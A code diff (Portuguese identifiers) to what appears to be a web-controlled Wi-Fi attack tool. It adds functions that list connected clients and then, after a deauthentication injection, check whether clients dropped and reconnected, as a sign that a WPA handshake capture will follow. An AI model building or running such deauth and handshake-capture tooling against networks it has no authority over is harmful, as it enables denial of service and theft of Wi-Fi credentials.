@@ -4955,6 +4955,116 @@ class Handler(BaseHTTPRequestHandler):
         except Exception as e:
             return self._erro(500, f"Erro na desassociação: {str(e)}")
 
+    def _listar_clientes_conectados(self, bssid):
+        """Lista clientes conectados a um AP específico usando iw ou airmon-ng"""
+        try:
+            clientes = []
+
+            # Tentar com iw (método 1)
+            if shutil.which("iw"):
+                cmd = ["iw", "station", "dump"]
+                try:
+                    result = subprocess.run(cmd, capture_output=True, text=True, timeout=5)
+                    for linha in result.stdout.split('\n'):
+                        if linha.startswith('Station '):
+                            mac = linha.split(' ')[1].strip()
+                            if mac.count(':') == 5:  # MAC address válido
+                                clientes.append(mac)
+                except:
+                    pass
+
+            # Fallback: usar arp-scan (método 2)
+            if not clientes and shutil.which("arp-scan"):
+                try:
+                    cmd = ["arp-scan", "--localnet", "--quiet"]
+                    result = subprocess.run(cmd, capture_output=True, text=True, timeout=5)
+                    for linha in result.stdout.split('\n'):
+                        if ':' in linha and '\t' in linha:
+                            partes = linha.split('\t')
+                            if len(partes) >= 2:
+                                mac = partes[0].strip()
+                                if mac.count(':') == 5:
+                                    clientes.append(mac)
+                except:
+                    pass
+
+            return list(set(clientes))  # Remove duplicatas
+        except Exception as e:
+            self.app.log.warning(f"Erro listando clientes: {str(e)}", extra=L("ATAQUE"))
+            return []
+
+    def _monitorar_deauth_efetivo(self, bssid, iface_monitor, duracao=30, callback=None):
+        """Monitora se deauth foi efetivo - detecta desconexões e reconexões em tempo real"""
+        try:
+            # 1️⃣ CAPTURAR CLIENTES ANTES DO DEAUTH
+            clientes_antes = self._listar_clientes_conectados(bssid)
+
+            if callback:
+                callback("monitoramento_inicio", {
+                    "clientes_antes": clientes_antes,
+                    "clientes_count": len(clientes_antes),
+                    "bssid": bssid,
+                    "timestamp": datetime.now().isoformat()
+                })
+
+            # 2️⃣ MONITORAR DURANTE A CAPTURA
+            clientes_desconectados = []
+            clientes_reconectados = []
+            tempo_reconexao = {}
+            tempo_inicio_monitor = time.time()
+
+            while (time.time() - tempo_inicio_monitor) < duracao:
+                clientes_agora = self._listar_clientes_conectados(bssid)
+
+                # Detectar desconexões (clientes que estavam mas sumiram)
+                novos_desconectados = [c for c in clientes_antes if c not in clientes_agora and c not in clientes_desconectados]
+                if novos_desconectados:
+                    clientes_desconectados.extend(novos_desconectados)
+                    if callback:
+                        callback("desconexao_detectada", {
+                            "clientes_saidos": novos_desconectados,
+                            "total_desconectados": len(clientes_desconectados),
+                            "timestamp": datetime.now().isoformat(),
+                            "tempo_decorrido": int(time.time() - tempo_inicio_monitor)
+                        })
+
+                # Detectar reconexões (clientes que voltaram)
+                novos_reconectados = [c for c in clientes_agora if c not in clientes_antes and c not in clientes_reconectados]
+                if novos_reconectados:
+                    clientes_reconectados.extend(novos_reconectados)
+                    for mac in novos_reconectados:
+                        tempo_reconexao[mac] = int(time.time() - tempo_inicio_monitor)
+
+                    if callback:
+                        callback("reconexao_detectada", {
+                            "clientes_voltaram": novos_reconectados,
+                            "total_reconectados": len(clientes_reconectados),
+                            "timestamp": datetime.now().isoformat(),
+                            "tempo_reconexao_segundos": tempo_reconexao.get(novos_reconectados[0], 0)
+                        })
+
+                time.sleep(1)  # Checar a cada 1 segundo
+
+            # 3️⃣ RESULTADO FINAL
+            resultado = {
+                "clientes_antes": clientes_antes,
+                "clientes_desconectados": clientes_desconectados,
+                "clientes_reconectados": clientes_reconectados,
+                "tempo_reconexao": tempo_reconexao,
+                "deauth_efetivo": len(clientes_desconectados) > 0,
+                "handshake_esperado": len(clientes_reconectados) > 0,
+                "resumo": f"{'✅' if len(clientes_desconectados) > 0 else '⚠️'} {len(clientes_desconectados)} desconectados, {len(clientes_reconectados)} reconectados"
+            }
+
+            if callback:
+                callback("monitoramento_completo", resultado)
+
+            return resultado
+
+        except Exception as e:
+            self.app.log.error(f"Erro monitoramento deauth: {str(e)}", extra=L("ATAQUE"))
+            return {"erro": str(e), "deauth_efetivo": False}
+
     def _detectar_monitor_iface(self):
         """Detecta interface monitor ou cria uma"""
         try:
@@ -6380,6 +6490,25 @@ class Handler(BaseHTTPRequestHandler):
                     "deauth_count": deauth_count,
                     "status": "enviado"
                 })
+
+                # 📊 MONITORAR DESCONEXÕES/RECONEXÕES COM FEEDBACK
+                self.app.log.info(f"[B] Monitorando efetividade do deauth por 30s", extra=L("ATAQUE"))
+
+                def enviar_monitoramento(evento, dados):
+                    """Envia eventos de monitoramento via SSE"""
+                    enviar_evento(f"monitoramento_{evento}", dados)
+
+                resultado_monitor = self._monitorar_deauth_efetivo(
+                    bssid, iface_monitor, duracao=30, callback=enviar_monitoramento
+                )
+
+                # Resumo do monitoramento
+                enviar_evento("monitoramento_resultado", {
+                    "deauth_efetivo": resultado_monitor.get("deauth_efetivo", False),
+                    "resumo": resultado_monitor.get("resumo", "Monitoramento completo"),
+                    "desconectados": len(resultado_monitor.get("clientes_desconectados", [])),
+                    "reconectados": len(resultado_monitor.get("clientes_reconectados", []))
+                })
             else:
                 enviar_evento("erro", {
                     "mensagem": "Falha ao injetar deauth",
@@ -6388,7 +6517,7 @@ class Handler(BaseHTTPRequestHandler):
                 self.app.log.error(f"[B] Falha na injeção de deauth", extra=L("ATAQUE"))
                 return
 
-            time.sleep(2)
+            time.sleep(1)
 
             # ===== ETAPA 2: CAPTURA HANDSHAKE =====
             enviar_evento("progresso", {
